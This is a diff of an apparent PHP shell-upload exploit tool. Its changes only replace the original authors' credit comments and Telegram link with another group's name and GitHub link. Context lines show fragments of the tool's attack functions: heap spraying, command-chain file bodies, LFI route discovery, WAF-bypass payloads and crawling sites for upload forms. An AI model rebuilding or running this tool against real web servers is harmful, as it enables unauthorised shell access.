@@ -20,8 +20,8 @@ try:
     _HAS_COLORAMA = True
 except ImportError:
     _HAS_COLORAMA = False
-# Coded By A8Fit#1337 & 1337-TE4M.
-# https://t.me/alktebh
+# Coded By S4ud!Ha4k3r#1337 & Saudi-Root.
+# https://github.com/S4udiHa4k3r
 import requests
 from requests.adapters import HTTPAdapter
 from requests.exceptions import (
@@ -306,7 +306,7 @@ def print_banner() -> None:
             f"[bright_white] PHP SHELL EXPLOIT [bold bright_blue]·[bright_white] t.me/alktebh[/]"
         )
         console.print(
-            f"[bright_white]     [bold bright_blue]·[bright_white] Credit: 1337-TE4M ([bold bright_blue]KTEBH WARRIORS[bright_white]) [bold bright_blue]·[bright_white]"
+            f"[bright_white]     [bold bright_blue]·[bright_white] Credit: S4udiHa4k3r ([bold bright_blue]Saudi-Root[bright_white]) [bold bright_blue]·[bright_white]"
         )
         console.print()
 
@@ -664,10 +664,8 @@ def merge_cve_id_list(*parts: str) -> str:
                 ordered.append(cve)
     return ",".join(ordered) if ordered else "unknown"
 
-# Coded By A8Fit#1337 & 1337-TE4M.
-# https://t.me/alktebh
-# Coded By A8Fit#1337 & 1337-TE4M.
-# https://t.me/alktebh
+# Coded By S4ud!Ha4k3r#1337 & Saudi-Root.
+# https://github.com/S4udiHa4k3r
 
 def wrap_progress_for_serialize_handler(progress_value: str, mode: str, *, marker: str = "") -> str:
     inner = marker or progress_value
@@ -835,9 +833,8 @@ def generate_heap_spray_fields(count: int, fp: PhpFingerprint) -> list[tuple[str
         fields.append((f"field_{i + 1:02d}", b"H" * chunk))
     return fields
 
-# Coded By A8Fit#1337 & 1337-TE4M.
-# https://t.me/alktebh
-
+# Coded By S4ud!Ha4k3r#1337 & Saudi-Root.
+# https://github.com/S4udiHa4k3r
 def build_chain_file_body(command: str, pad: int, heap_align: int) -> bytes:
     pad = max(1, min(pad, 8192))
     align = max(0, min(heap_align, pad))
@@ -1125,8 +1122,8 @@ def discover_active_lfi_route(session: requests.Session, config: PoCConfig, targ
         console.print("[bright_white][AUTO-LFI] No reliable LFI param discovered.[/]")
     return None
 
-# Coded By A8Fit#1337 & 1337-TE4M.
-# https://t.me/alktebh
+# Coded By S4ud!Ha4k3r#1337 & Saudi-Root.
+# https://github.com/S4udiHa4k3r
 
 def ensure_lfi_templates_for_chain(session: requests.Session, config: PoCConfig, target_url: str, sid: str) -> tuple[PoCConfig, Optional[LfiDiscoveryHit]]:
     if load_lfi_url_templates(config):
@@ -1412,8 +1409,8 @@ def parse_core_memory_events(body: str, status_code: int) -> list[str]:
         events.append("core:generic-progress-signature")
     return events
 
-# Coded By A8Fit#1337 & 1337-TE4M.
-# https://t.me/alktebh
+# Coded By S4ud!Ha4k3r#1337 & Saudi-Root.
+# https://github.com/S4udiHa4k3r
 
 def classify_cve_from_events(events: list[str], fp: PhpFingerprint) -> str:
     has_618 = any(e.startswith("oom:") for e in events)
@@ -2208,9 +2205,8 @@ def check_vulnerability(session: requests.Session, config: PoCConfig) -> tuple[b
 
     all_payloads = build_waf_payloads()
     all_payloads.append(("standard_check", build_payload("check", token=marker), "application/octet-stream"))
-    # Coded By A8Fit#1337 & 1337-TE4M.
-    # https://t.me/alktebh
-
+# Coded By S4ud!Ha4k3r#1337 & Saudi-Root.
+# https://github.com/S4udiHa4k3r
     for ext in config.extensions:
         for pname, pdata, pct in all_payloads:
             if not config.quiet:
@@ -2606,9 +2602,8 @@ def fetch_page_html(session: requests.Session, url: str, config: PoCConfig, time
     if resp.status_code >= 400:
         return None
     return resp.text or ""
-# Coded By A8Fit#1337 & 1337-TE4M.
-# https://t.me/alktebh
-
+# Coded By S4ud!Ha4k3r#1337 & Saudi-Root.
+# https://github.com/S4udiHa4k3r
 
 def crawl_forms_on_site(session: requests.Session, base_url: str, config: PoCConfig) -> list[UploadHandler]:
     origin = get_origin(base_url)
@@ -3245,9 +3240,8 @@ def main(argv: Optional[list[str]] = None) -> int:
         config, discovered = prepare_target_config(session, config, config.target_url)
         endpoint = discovered or config.target_url
         console.print(f"[bright_blue]Upload handler[/] [bright_white]{endpoint}[/] [bright_blue]field={config.upload_field}[/]")
-# Coded By A8Fit#1337 & 1337-TE4M.
-# https://t.me/alktebh
-
+# Coded By S4ud!Ha4k3r#1337 & Saudi-Root.
+# https://github.com/S4udiHa4k3r
     exit_code = 0
     if args.check:
         if args.exploit and shell:
@@ -3268,5 +3262,5 @@ def main(argv: Optional[list[str]] = None) -> int:
 
 if __name__ == "__main__":
     sys.exit(main())
-    # Coded By A8Fit#1337 & 1337-TE4M.
-    # https://t.me/alktebh
+    # Coded By S4ud!Ha4k3r#1337 & Saudi-Root.
+    # https://github.com/S4udiHa4k3r
